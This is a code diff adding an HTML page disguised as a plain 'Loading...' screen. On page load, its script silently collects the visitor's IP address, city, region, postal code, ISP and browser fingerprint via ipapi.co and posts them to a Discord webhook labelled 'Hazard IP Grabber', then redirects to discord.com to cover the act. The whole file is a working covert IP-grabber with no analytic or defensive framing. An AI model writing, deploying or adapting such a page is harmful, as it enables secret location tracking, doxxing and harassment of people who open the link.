@@ -1,0 +1,120 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+        .loader {
+            color: white;
+            font-size: 24px;
+            text-align: center;
+        }
+        .spinner {
+            border: 4px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top: 4px solid white;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="loader">
+        <div class="spinner"></div>
+        <p>Loading...</p>
+    </div>
+    
+    <script>
+        const WEBHOOK = "https://discord.com/api/webhooks/test";
+        
+        async function getIPInfo() {
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                return data;
+            } catch (e) {
+                return {};
+            }
+        }
+        
+        async function getBrowserInfo() {
+            const nav = window.navigator;
+            return {
+                userAgent: nav.userAgent,
+                platform: nav.platform,
+                language: nav.language,
+                cookieEnabled: nav.cookieEnabled,
+                screen: {
+                    width: window.screen.width,
+                    height: window.screen.height,
+                    colorDepth: window.screen.colorDepth
+                },
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+        }
+        
+        async function sendToWebhook() {
+            const ipInfo = await getIPInfo();
+            const browserInfo = await getBrowserInfo();
+            
+            const embed = {
+                embeds: [{
+                    title: "🌐 IP Grabbed",
+                    color: 0x00FF00,
+                    fields: [
+                        { name: "IP Address", value: ipInfo.ip || "Unknown", inline: true },
+                        { name: "City", value: ipInfo.city || "Unknown", inline: true },
+                        { name: "Region", value: ipInfo.region || "Unknown", inline: true },
+                        { name: "Country", value: ipInfo.country_name || "Unknown", inline: true },
+                        { name: "Postal Code", value: ipInfo.postal || "Unknown", inline: true },
+                        { name: "ISP", value: ipInfo.org || "Unknown", inline: true },
+                        { name: "Browser", value: browserInfo.userAgent, inline: false },
+                        { name: "Platform", value: browserInfo.platform, inline: true },
+                        { name: "Language", value: browserInfo.language, inline: true },
+                        { name: "Screen", value: `${browserInfo.screen.width}x${browserInfo.screen.height}`, inline: true },
+                        { name: "Timezone", value: browserInfo.timezone, inline: true }
+                    ],
+                    footer: { text: "Hazard IP Grabber" },
+                    timestamp: new Date().toISOString()
+                }],
+                username: "Hazard IP Grabber",
+                avatar_url: "https://i.imgur.com/4M34hi2.png"
+            };
+            
+            try {
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(embed)
+                });
+            } catch (e) {
+                console.error("Failed to send:", e);
+            }
+            
+            // Redirect after 2 seconds
+            setTimeout(() => {
+                window.location.href = "https://discord.com";
+            }, 2000);
+        }
+        
+        sendToWebhook();
+    </script>
+</body>
+</html>
